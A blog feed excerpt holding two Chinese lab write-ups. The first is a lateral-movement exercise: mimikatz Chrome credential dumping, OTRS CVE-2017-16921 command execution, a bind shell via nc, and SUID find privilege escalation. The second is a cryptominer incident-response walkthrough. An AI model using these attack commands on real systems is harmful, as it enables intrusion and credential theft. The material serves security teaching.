-      <link>https://yuexuan521.github.io/zh/posts/%E6%A8%AA%E5%90%91%E6%B8%97%E9%80%8F%E5%86%85%E7%BD%91%E5%B7%A5%E5%8D%95%E7%B3%BB%E7%BB%9F/</link>
-      <pubDate>Tue, 27 Oct 2026 09:00:00 +0800</pubDate>
-      <guid>https://yuexuan521.github.io/zh/posts/%E6%A8%AA%E5%90%91%E6%B8%97%E9%80%8F%E5%86%85%E7%BD%91%E5%B7%A5%E5%8D%95%E7%B3%BB%E7%BB%9F/</guid>
-      <description>通过使用mimikatz工具破解用户浏览器保存的凭据，并同时将破解后的凭据登录OA工单系统，成功利用该工单系统的漏洞，返回shell命令，最后进行提权操作，了解并掌握如何进行信息搜集用户的可利用的信息。</description>
-      <content:encoded><![CDATA[<blockquote>
-<p>注：本文部分配图在原始文档或实验环境中已不可用，仅保留可用的本地配图与文字。</p>
-</blockquote>
-<h2 id="实验目的">【实验目的】</h2><p>通过使用mimikatz工具破解用户浏览器保存的凭据，并同时将破解后的凭据登录OA工单系统，成功利用该工单系统的漏洞，返回shell命令，最后进行提权操作，了解并掌握如何进行信息搜集用户的可利用的信息。</p>
-<h2 id="知识点">【知识点】</h2><p>横向渗透</p>
-<h2 id="实验原理">【实验原理】</h2><p>Mimikatz是一款功能强大的轻量级调试神器，通过它你可以提升进程权限注入进程读取进程内存，当然他最大的亮点就是他可以直接从Isass.exe进程中获取当前登录系统用户名的密码。</p>
-<h2 id="软件工具">【软件工具】</h2><ul>
-<li>服务器：Windows Server 2008 1台；防火墙 1台；Centos 7 1台；Windows 10 2台；Windows 2016 2台；</li>
-<li>交换机/路由：交换机 4台；路由器 1台；</li>
-<li>软件：frp；SocksCap64；谷歌浏览器；mimikatz；netcat；</li>
-</ul>
-<h2 id="实验拓扑">【实验拓扑】</h2><h2 id="实验预期">【实验预期】</h2><p>1.收集xiaowang浏览器凭据
-2.收集工单系统CMS版本信息
-3.利用CMS漏洞进行远程命令执行</p>
-<h2 id="实验步骤">【实验步骤】</h2><h3 id="1利用frp代理建立二级隧道">1.利用frp代理建立二级隧道</h3><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左下方的【攻击机2-Windows】，按右键，在弹出的菜单中选择【控制台】，登录【攻击机2-Windows】界面。</p>
-<p>双击打开攻击机2-windows桌面【工具】的【frp】文件夹，在该文件夹空白处，右键弹出菜单，选择【在此处打开命令提示符】。</p>
-<p>在命令提示符窗口中，输入以下命令，开启本地服务端代理监听7000端口。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c frps.ini
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并按下回车，远程连接目标服务器的SSH202.1.10.57服务器，ssh用户名为【test】，密码为【Com.1234】。如下图所示。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh test@202.1.10.57
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并按多次回车，执行frpc客户端与服务端连接。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c /tmp/frpc.ini &amp;
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并按多次回车，在网站门户2中开启frp服务端程序。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c /tmp/frps.ini &amp;
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>双击打开桌面上的远程桌面，下拉【计算机】，选择【202.1.10.34】，单击【连接】按钮，连接目标202.1.10.34服务器。</p>
-<p>进入远程桌面窗口，关闭服务器管理器窗口，在桌面shift+右键弹出菜单，选择【在此处打开命令提示符】。</p>
-<p>输入命令并按回车，在网站门户1中开启frp客户端程序。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c frpc.ini
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>依次双击打开桌面上的【工具】→【SocksCap64-4.7】文件夹，并双击打开【SocksCap64.exe】socks代理客户端软件。</p>
-<blockquote>
-<p>注：打开SocksCap64.exe会有些慢。</p>
-</blockquote>
-<p>在socks代理客户端软件窗口中，双击【远程桌面连接*32】图标。</p>
-<p>弹出远程桌面连接窗口，在计算机下拉框选择【10.0.18.22:1111】，完成后按回车。</p>
-<blockquote>
-<p>注：在第八单元的8.2子任务中将LCX添加注册表启动项，由本地3389端口转发本地1111端口，绕过防火墙限制。</p>
-</blockquote>
-<p>等待目标远程连接。</p>
-<p>等待目标远程连接后，弹出内网10.0.18.22窗口界面，。</p>
-<h3 id="2收集xiaowang浏览器凭据">2.收集xiaowang浏览器凭据</h3><p>在远程窗口【10.0.18.22:1111】，右键弹出菜单，选择【在此处打开命令提示符】。</p>
-<p>输入以下命令并按回车，进入xiaowang用户下的【Appdata】目录。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd C:\Users\xiaowang.ZHIDA\AppData
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并按回车，使用wmic命令获取当前所有的快捷方式，可查看当前用户安装程序为谷歌浏览器。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">wmic PATH Win32_ShortcutFile get name /FORMAT:table
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并按回车，使用mimikatz的<code>dpapi::chrome</code>模块破解谷歌保存的凭据，保存凭据URL【http://10.0.20.12/otrs/index.pl】，用户名为【root@localhost】，密码为【admin】，猜测此账号为系统管理员。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz &#34;dpapi::chrome /in:&#34;&#34;&#34;C:\Users\xiaowang.ZHIDA\AppData\Local\Google\Chrome\User Data\Default\Login Data&#34;&#34;&#34; /unprotect&#34; exit
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>回到攻击机2-windows界面，打开socks代理客户端，双击【Google Chrome* 64】图标。</p>
-<p>在地址栏中输入URL【http://10.0.20.12/otrs/index.pl】，进入内网OA工单系统登录页面。</p>
-<p>在登录页面中，输入用户名为【root@localhost】，密码为【admin】，最后单击【登录】按钮，进入管理员OA工单系统管理页面。</p>
-<h3 id="3寻找该工单系统cms版本信息">3.寻找该工单系统CMS版本信息</h3><p>按F12进入开发者工具，单击【Network】选项卡，并重新刷新浏览器页面。</p>
-<p>单击下方【Name】的【index.pl】，并单击【Headers】选项卡，进入该页面的HTTP响应头。</p>
-<p>在HTTP响应头的【x-powered-By】发现该OTRS工单系统的版本为【5.0.24】。</p>
-<blockquote>
-<p>注：收集OTRS的5.0.24CMS漏洞信息，CVE-2017-16921可进行远程命令执行，并影响OTRS的版本有4.0.1 - 4.0.26, 5.0.0 - 5.0.24, 6.0.0 - 6.0.1。</p>
-</blockquote>
-<h3 id="4利用cms漏洞远程命令执行">4.利用CMS漏洞远程命令执行</h3><p>在地址栏输入【http://10.0.20.12/otrs/index.pl?Action=AdminSysConfig;Subaction=Edit;SysConfigSubGroup=Crypt%3A%3APGP;SysConfigGroup=Framework】并按回车，进入PGP配置模块。</p>
-<p>在【PGP】选项处，下拉菜单，选择【是】，启用PGP模块插件，PGP模块插件，执行命令。</p>
-<p>在【PGP::Bin】选项处，修改为【/usr/bin/python3】，此处使用python3命令，进行正向TCP连接。</p>
-<blockquote>
-<p>注：当修改为【/usr/bin/python】，并单击最下方的【更新】按钮，则提示为【错误：文件不存在】，因此此处尝试填写【/usr/bin/python3】。</p>
-</blockquote>
-<p>打开桌面【工具】的<code>python_bind_tcp.txt</code>文件，全选复制payload代码。</p>
-<p>替换粘贴至【PGP::Options】的参数，填写为python3的参数值，目的为开启目标服务器的本地端口9999。</p>
-<p>单击下方【更新】按钮。</p>
-<blockquote>
-<p>注：若网页刷新慢再次单击【更新】按钮。</p>
-</blockquote>
-<p>在地址栏输入【http://10.0.20.12/otrs/index.pl?Action=AdminPGP】并按回车，打开PGP密钥管理页面，执行保存的命令。</p>
-<blockquote>
-<p>注：若网页刷新慢再次执行URL。</p>
-</blockquote>
-<p>回到socks代理客户端界面，双击打开命令提示符图标。</p>
-<p>弹出命令提示符窗口，输入以下命令按回车，使用cd命令进入桌面【工具】文件夹目录下。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd C:\Users\Administrator\Desktop\工具
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并按回车，使用netcat工具监听目标IP【10.0.20.12】的【9999】本地端口，结果返回显示【10.0.20.12 9999 (?) open】，证明目标端口9999已开启，正向TCP连接成功。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">nc -nv 10.0.20.12 9999
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并按回车，使用python命令返回TTY shell。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">python3 -c &#39;import pty;pty.spawn(&#34;/bin/bash&#34;)&#39;;
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并按回车，查找可利用具有SUID权限的程序，可看到目标主机的find程序具有SUID权限。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">find / -xdev -type f -perm /4000 -exec ls -al {} \; 2&gt; /dev/null
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并按回车，利用find命令提权并返回shell会话。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">find . -exec /bin/bash -p \;
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入whoami并按回车，显示当前用户为root用户，提权成功。</p>
-<h2 id="实验结论">【实验结论】</h2><p>通过上述操作，使用mimikatz工具破解用户浏览器保存的凭据，并同时将破解后的凭据登录OA工单系统，成功利用该工单系统的漏洞，返回shell命令，最后进行提权操作，了解并掌握如何进行信息搜集用户的可利用的信息，符合实验预期。</p>
-]]></content:encoded>
-    </item>
-    <item>
-      <title>挖矿木马应急实验</title>
-      <link>https://yuexuan521.github.io/zh/posts/%E6%8C%96%E7%9F%BF%E6%9C%A8%E9%A9%AC%E5%BA%94%E6%80%A5%E5%AE%9E%E9%AA%8C/</link>
-      <pubDate>Sun, 25 Oct 2026 09:00:00 +0800</pubDate>
-      <guid>https://yuexuan521.github.io/zh/posts/%E6%8C%96%E7%9F%BF%E6%9C%A8%E9%A9%AC%E5%BA%94%E6%80%A5%E5%AE%9E%E9%AA%8C/</guid>
-      <description>从安全告警定位失陷主机，排查挖矿进程、计划任务与持久化项，并完成清除。</description>
-      <content:encoded><![CDATA[<blockquote>
-<p>注：本文部分配图在原始文档或实验环境中已不可用，仅保留可用的本地配图与文字。</p>
-</blockquote>
-<h2 id="实验目的">【实验目的】</h2><p>通过本次实验需要掌握如何通过安全产品告警信息，定位具体主机，在主机上排查恶意文件并通过天擎或手工的方式进行清除。</p>
-<h2 id="知识点">【知识点】</h2><p>进行此实验需要掌握系统排查方法，日志排查方法，安全设备使用等。</p>
-<h2 id="场景描述">【场景描述】</h2><p>小王是一名信息安全从业人员，在安全行业从业多年，这天他接到公司电话，A公司部署的态势感知产品告警遭遇挖矿，具体挖矿程序类型未知，遂派遣小王去进行故障排除。</p>
-<h2 id="实验原理">【实验原理】</h2><p>通过态势感知告警信息定位沦陷主机，并登录查看主机现象，初步确认主机沦陷。之后通过系统排查定位恶意文件并对其行为分析。了解挖矿程序后，通过天擎等安全产品进行木马查杀，根除威胁。最后，通过网神漏扫等产品进行风险点发现，防患于未然。</p>
-<h2 id="实验设备">【实验设备】</h2><ul>
-<li>安全设备：防火墙2台，openvas漏洞扫描器，天眼分析平台1套，天擎1台、WAF加固_A1台。</li>
-<li>网络设备：路由器1台，交换机3台。</li>
-<li>主机终端：kali linux 1台，Windows7主机3台，ubuntu16.04 2台，centos2台</li>
-</ul>
-<h2 id="软件工具">【软件工具】</h2><ul>
-<li>操作系统：Windows 7 * 1台</li>
-<li>天擎：CentOS</li>
-<li>终端连接工具：putty</li>
-<li>集成环境：Busybox 、宝塔(Linux)、PHPstudy(Linux)</li>
-<li>浏览器：谷歌浏览器</li>
-</ul>
-<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-005e5fe40ded.webp">
-        <img src="/images/emergency/em-005e5fe40ded.webp"
-             alt="642147ba11c25"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1079" height="721"/>
-    </a>
-</div>
-</p>
-<p>挖矿木马应急场景拓扑图</p>
-<h2 id="实验目标">【实验目标】</h2><ol>
-<li>学会态势感知等安全产品的使用。</li>
-<li>通过系统排查找到恶意计划任务、进程、IP以及挖矿程序。</li>
-<li>通过临时处置措施，抑制感染范围的扩大。</li>
-<li>利用天擎对OA系统进行木马查杀，消除威胁。</li>
-<li>利用漏扫对OA系统扫描，发现风险点并进行修复。</li>
-</ol>
-<h2 id="实验思路">【实验思路】</h2><ol>
-<li>通过天眼分析平台告警信息，定位沦陷主机并登录排查。查看主机现象，通过系统排查定位可疑文件后上传到威胁情报平台获取IOC信息。从而确定是否为恶意文件。当确定主机沦陷时，进行临时处置措施。</li>
-<li>以矿池地址为线索，了解网络框架后，确定感染范围。</li>
-<li>分析挖矿木马行为，进行手工清除或通过专杀工具进行查杀。</li>
-<li>木马清除后，进行漏洞扫描发现隐藏风险点，并进行修复处理。</li>
-</ol>
-<h2 id="实验步骤">【实验步骤】</h2><h3 id="1判断遭遇的挖矿木马事件">1.判断遭遇的挖矿木马事件。</h3><p>登录拓扑图中的Admin_A设备。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-872141e41995.webp">
-        <img src="/images/emergency/em-872141e41995.webp"
-             alt="642148314817a"
-             
-             loading="lazy" decoding="async" width="1391" height="898"/>
-    </a>
-</div>
-</p>
-<p>Admin_A终端</p>
-<p>（如果天眼正常升级情报版本，则跳过此步骤）通过Admin_A终端，访问流量传感器https://10.1.1.197（以实际设备ip为准）输入账号admin密码!1fw@2soc#3vpn登录。单击【规则配置】→【自定义威胁情报】→【新增】，新增规则，单击【保存】按钮。单击【启用】按钮，启用规则。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-03e10e7cf183.webp">
-        <img src="/images/emergency/em-03e10e7cf183.webp"
-             alt="64e6c0a7dcd6c"
-             
-             loading="lazy" decoding="async" width="1264" height="447"/>
-    </a>
-</div>
-</p>
-<p>自定义威胁情报</p>
-<p>新增挖矿威胁情报</p>
-<p>规则新增开启</p>
-<p>安全人员到达现场后，通过Admin_A终端，访问流量分析平台天眼，查看设备告警信息。通过浏览器访问天眼设备地址https://10.1.1.198（以实际设备ip为准）。输入管理员账号tapadmin密码!1fw@2soc#3vpn，单击【立即登录】按钮。</p>
-<p>管理员登录</p>
-<p>单击【监测中心】→【监测工作台】菜单，切换到工作台界面，可以看到设备告警信息，失陷主机1台。</p>
-<p>查看告警信息</p>
-<p>单击【失陷主机】模块，查看沦陷主机为172.16.12.3。</p>
-<p>查看沦陷主机</p>
-<p>根据天眼告警信息，了解到沦陷主机为OA终端。切换到OA_A终端，登录root账号，输入top命令未见异常进程，虽然CPU空闲率为100%，但安全人员通过鼠标移动/拖动窗口的情况明显感觉到机器运行迟缓。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-d49e545fb401.webp">
-        <img src="/images/emergency/em-d49e545fb401.webp"
-             alt="挖矿木马应急实验：1.判断遭遇的挖矿木马事件。 配图 4"
-             
-             loading="lazy" decoding="async" width="1289" height="505"/>
-    </a>
-</div>
-</p>
-<p>Top结果</p>
-<p>进一步通过vmstat命令进行确认，可以发现CPU使用率为50%左右，而进程参数r值超过了cpu真实数量，并且在此期间top命令中的id值一直为100%,，以此推断存在隐藏进程，并且hook了相关readdir等方法。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vmstat 5 10
-</span></span></code></pre></td></tr></table>
-</div>
-</div><blockquote>
-<p>vmstat [选项] [时间间隔] [次数]
-常用选项
--a：显示活跃和非活跃内存。
--s：打印汇总统计信息，只显示一次结果。
--w：显示交换内存使用情况。
--n：抑制输出列头，当输出重定向到文件或与其他命令结合使用时很有用。</p>
-</blockquote>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-2995282ebac1.webp">
-        <img src="/images/emergency/em-2995282ebac1.webp"
-             alt="挖矿木马应急实验：1.判断遭遇的挖矿木马事件。 配图 5"
-             
-             loading="lazy" decoding="async" width="1304" height="417"/>
-    </a>
-</div>
-</p>
-<p>Vmstat 结果</p>
-<blockquote>
-<p>输出结果通常包含多列，以下是几个重要的列及其含义：</p>
-<ol>
-<li><strong>procs</strong>：
-<ul>
-<li><strong>r</strong>：等待CPU运行的进程数（不包括正在运行的进程和不可中断的睡眠进程）。高数值表示CPU压力大。</li>
-<li><strong>b</strong>：处于不可中断睡眠状态的进程数，通常是因为等待I/O完成。</li>
-</ul>
-</li>
-<li><strong>memory</strong>：
-<ul>
-<li><strong>swpd</strong>：交换使用的内存总量，如果这个值不为0，表示系统正在进行磁盘交换，可能表明内存不足。</li>
-<li><strong>free</strong>：空闲的物理内存。</li>
-<li><strong>buff</strong>：用作缓冲的内存大小。</li>
-<li><strong>cache</strong>：用作缓存的内存大小。</li>
-</ul>
-</li>
-<li><strong>swap</strong>：
-<ul>
-<li>si：从磁盘换入到内存的交换页数量（每秒）。</li>
-<li>so：从内存换出到磁盘的交换页数量（每秒）。si和so非零值表明正在进行磁盘交换。</li>
-</ul>
-</li>
-<li><strong>io</strong>：
-<ul>
-<li>bi：从块设备读取的数据量（每秒，单位：块）。</li>
-<li>bo：写入到块设备的数据量（每秒，单位：块）。</li>
-</ul>
-</li>
-<li><strong>system</strong>：
-<ul>
-<li>in：每秒中断次数，包括硬中断和软中断。</li>
-<li>cs：每秒上下文切换次数。高数值可能意味着CPU花费大量时间在任务调度上，而不是在真正的工作上。</li>
-</ul>
-</li>
-<li><strong>cpu</strong>：
-<ul>
-<li>us：用户CPU时间百分比，表示在用户模式下运行的进程消耗的CPU时间。</li>
-<li>sy：系统CPU时间百分比，表示在内核模式下运行的进程消耗的CPU时间。</li>
-<li>id：空闲CPU时间百分比。</li>
-<li>wa：等待I/O完成的CPU时间百分比。</li>
-<li>st：被hypervisor偷走的CPU时间百分比（仅在虚拟化环境中相关）。</li>
-</ul>
-</li>
-</ol>
-</blockquote>
-<p>通过前面的结果确定主机已经沦陷，依据应急步骤，在系统入侵排查过程中，发现系统命令被删。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-4e2c9ab2dd38.webp">
-        <img src="/images/emergency/em-4e2c9ab2dd38.webp"
-             alt="挖矿木马应急实验：1.判断遭遇的挖矿木马事件。 配图 6"
-             
-             loading="lazy" decoding="async" width="514" height="72"/>
-    </a>
-</div>
-</p>
-<p>系统命令被删</p>
-<p>【crontab -l】查看计划任务，存在定时任务，内容为每15分钟下载并运行sByq0rym脚本。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-6cc2b9c86196.webp">
-        <img src="/images/emergency/em-6cc2b9c86196.webp"
-             alt="挖矿木马应急实验：1.判断遭遇的挖矿木马事件。 配图 7"
-             
-             loading="lazy" decoding="async" width="1440" height="86"/>
-    </a>
-</div>
-</p>
-<p>异常计划任务</p>
-<p>由于一些系统命令被删，并且挖矿木马在运行后会修改系统命令，又或者修改动态链接库从而隐藏可疑进程。如修改ps输出内容，此时直接使用ps命令时，会导致查询不准确。因此这里使用Linux命令集成工具busybox（/opt目录）进行排查。</p>
-<p>先给与busybox可执行权限，之后排查可疑端口，看到大量syn包，访问的端口服务为redis（端口号6379）。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">chmod a+x /opt/busybox
-</span></span></code></pre></td></tr></table>
-</div>
-</div><div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">/opt/busybox netstat -ntap
-</span></span></code></pre></td></tr></table>
-</div>
-</div><blockquote>
-<p><code>netstat</code>: 命令本身。</p>
-<p><code>-n</code>: 以数字形式显示IP地址和端口号，而不是解析为主机名和服务名。</p>
-<p><code>-t</code>: 仅显示TCP连接。</p>
-<p><code>-a</code>: 显示所有连接（监听和非监听）。</p>
-<p><code>-p</code>: 显示建立连接的进程PID和名称。</p>
-</blockquote>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-8b10997d8ad3.webp">
-        <img src="/images/emergency/em-8b10997d8ad3.webp"
-             alt="挖矿木马应急实验：1.判断遭遇的挖矿木马事件。 配图 8"
-             
-             loading="lazy" decoding="async" width="1440" height="646"/>
-    </a>
-</div>
-</p>
-<p>端口链接</p>
-<p>依据可疑端口的进程，定位具体链接文件为watchdogs，通过ftp服务或其它方式将此文件移动到Admin_A终端。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ls -l /proc/$PID/exe
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-2cadbe869ddd.webp">
-        <img src="/images/emergency/em-2cadbe869ddd.webp"
-             alt="挖矿木马应急实验：1.判断遭遇的挖矿木马事件。 配图 9"
-             
-             loading="lazy" decoding="async" width="1209" height="70"/>
-    </a>
-</div>
-</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-a308292ece8c.webp">
-        <img src="/images/emergency/em-a308292ece8c.webp"
-             alt="挖矿木马应急实验：1.判断遭遇的挖矿木马事件。 配图 10"
-             
-             loading="lazy" decoding="async" width="918" height="100"/>
-    </a>
-</div>
-</p>
-<p>定位挖矿文件</p>
-<p>访问奇安信威胁情报中心(<a href="https://ti.qianxin.com"target="_blank" rel="noopener noreferrer">https://ti.qianxin.com</a>)，单击【文件】→【+】进行文件上传。（此步骤需联网）</p>
-<p>上传可疑文件</p>
-<p>将可执行文件watchdogs上传威胁分析平台，确定为恶意文件。以下为关键信息：
-确定为恶意文件。</p>
-<p>确定为恶意文件</p>
-<p>网络行为。</p>
-<p>访问域名</p>
-<p>威胁情报信息。</p>
-<p>威胁情报信息</p>
-<p>返回OA_A终端，通过挖矿木马文件运行时间、定时任务创建/编辑时间判断挖矿木马上传并运行大致事件范围。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">stat /usr/sbin/watchdogs
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-b4c61f3ac264.webp">
-        <img src="/images/emergency/em-b4c61f3ac264.webp"
-             alt="挖矿木马应急实验：1.判断遭遇的挖矿木马事件。 配图 11"
-             
-             loading="lazy" decoding="async" width="1125" height="355"/>
-    </a>
-</div>
-</p>
-<p>挖矿文件修改时间</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-f87d117f3550.webp">
-        <img src="/images/emergency/em-f87d117f3550.webp"
-             alt="挖矿木马应急实验：1.判断遭遇的挖矿木马事件。 配图 12"
-             
-             loading="lazy" decoding="async" width="1174" height="322"/>
-    </a>
-</div>
-</p>
-<p>计划任务文件修改时间</p>
-<p>通过连接矿池时间作为依据，切换到Admin终端，访问天眼并登录。单击【威胁感知】→【告警列表】菜单，时间范围可根据日常安全运维的工作安排进行设定，如企业日常排查一遍，发现问题并及时上报，可以将范围缩短到一个月或一周。设定受害ip为OA地址，告警类型全选，单击【查询】进行筛选。</p>
-<p>矿池访问记录筛选</p>
-<p>通过天眼筛选信息，了解到第一次告警于3月26日18时，攻击者IP为203.107.32.162，数目为82条，单击【详情】查看具体内容。</p>
-<p>第一次告警时间</p>
-<p>单击【原始告警列表】菜单，确定首次矿池连接时间为3月26日16时39分。</p>
-<p>首次连接矿池时间</p>
-<p>感染主机在进行挖矿时会与矿池进行链接，可通过IDS/IPS等安全设备进行流量分析，筛选出已感染主机。单击【分析中心】菜单，下拉选择【高级模式】选项，下拉勾选【网络日志】。</p>
-<p>配置日志筛选</p>
-<p>时间范围为近七天进行搜索。</p>
-<p>配置时间范围</p>
-<p>通过日志分析，确定沦陷的主机仅有OA系统。</p>
-<p>确定沦陷主机</p>
-<p>统计失陷主机信息：包括网络架构、主机数据、系统类型等信息。确认已经感染挖矿木马watchdogs。根据木马特性，划分风险区域。</p>
-<table>
-  <thead>
-      <tr>
-          <th>序号</th>
-          <th>主机IP</th>
-          <th>系统类型</th>
-          <th>中间件</th>
-          <th>数据库</th>
-          <th>备注</th>
-      </tr>
-  </thead>
-  <tbody>
-      <tr>
-          <td>1</td>
-          <td>172.16.12.3</td>
-          <td>Centos7.5.1804 3.10.0-862.11.6.el7.x86_64</td>
-          <td>Apache2.4.7</td>
-          <td>Mariadb 5.5.62</td>
-          <td>DMZ</td>
-      </tr>
-  </tbody>
-</table>
-<p>通过网络拓扑了解，该主机存在于DMZ区，在此区域中另一台web服务器并未感染。根据防火墙规则，了解到DMZ区除外网环境外，仅能访问天擎控制中心，通过排查其并未感染。</p>
-<h3 id="2处置措施">2.处置措施。</h3><p>登录Admin_A终端，通过浏览器访问防火墙管理页面http://10.10.10.3（以实际设备ip为准），输入账户admin密码password登录。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-c562c6b35ea0.webp">
-        <img src="/images/emergency/em-c562c6b35ea0.webp"
-             alt="挖矿木马应急实验：2.处置措施。 配图 13"
-             
-             loading="lazy" decoding="async" width="1440" height="912"/>
-    </a>
-</div>
-</p>
-<p>登录防火墙管理页面</p>
-<p>通过配置对象的方式，阻断内网对恶意域名的访问，以及对其他主机的攻击请求（不同防火墙的设置不同，但原理类似）：单击【防火墙】→【别名管理】菜单，单击【添加】按钮。这个操作与之前的断网处理相同，封禁的都是客户端，若是主机存在重要任务，此方法欠妥，可以通过后续的对象配置进行封堵，因此这里仅做介绍。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-b19845d7f3b2.webp">
